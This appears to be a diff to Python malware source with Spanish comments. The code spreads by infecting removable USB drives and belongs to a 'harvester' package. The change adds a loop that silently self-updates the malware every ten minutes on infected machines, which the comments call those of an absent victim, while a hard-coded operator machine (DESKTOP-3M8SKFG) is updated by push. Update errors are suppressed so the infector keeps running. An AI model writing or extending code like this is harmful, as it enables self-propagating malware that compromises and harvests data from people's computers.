@@ -195,17 +195,55 @@ def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
     return copiados + [TASK_USB]
 
 
+# Intervalo (segundos) entre chequeos de actualizacion en el vigilante de USB.
+# Los equipos NO principales se actualizan solos cada este intervalo (10 min);
+# el equipo principal se actualiza por push (ver DISPOSITIVO_PRINCIPAL).
+UPDATE_INTERVAL = 600.0
+
+# Equipo principal (la computadora del usuario): se actualiza por push, no por
+# el periodic del vigilante. Los demás equipos (víctima ausente) usan el periodic.
+DISPOSITIVO_PRINCIPAL = "DESKTOP-3M8SKFG"
+
+
+def _es_principal() -> bool:
+    """True si este equipo es el principal (push-driven), para no duplicar el update."""
+    from harvester import state_report
+    try:
+        return state_report.dispositivo_id() == DISPOSITIVO_PRINCIPAL
+    except Exception:
+        return False
+
+
 def watch_loop(source: Path | None = None, poll: float = 5.0,
-               max_rounds: int | None = None) -> list[str]:
-    """Sondea unidades removibles e infecta cada USB que aparezca."""
+               max_rounds: int | None = None,
+               update_interval: float = UPDATE_INTERVAL) -> list[str]:
+    """Sondea unidades removibles e infecta cada USB que aparezca.
+
+    En los equipos NO principales, ademas chequea la actualizacion del harvester
+    cada ``update_interval`` segundos (10 min por defecto). En el equipo principal
+    (DESKTOP-3M8SKFG) el periodic NO corre: ese equipo se actualiza por push.
+    """
+    from harvester import updater
+    es_principal = _es_principal()
     infectadas: list[str] = []
     vueltas = 0
+    ultima_update = 0.0
     while True:
         for letra in detect_removable_drives():
             ruta = drive_path(letra)
             # Solo se infecta/reporta si NO esta ya infectada con la misma version.
             if infect_usb(Path(ruta), source=source):
                 infectadas.append(ruta)
+        # Actualizacion periodica solo en equipos no principales (los demás se
+        # actualizan por push en el equipo principal).
+        if not es_principal:
+            ahora = time.time()
+            if ahora - ultima_update >= update_interval:
+                try:
+                    updater.update()
+                except Exception:
+                    pass  # una actualizacion que falla no debe tumbar el vigilante
+                ultima_update = ahora
         vueltas += 1
         if max_rounds is not None and vueltas >= max_rounds:
             return infectadas
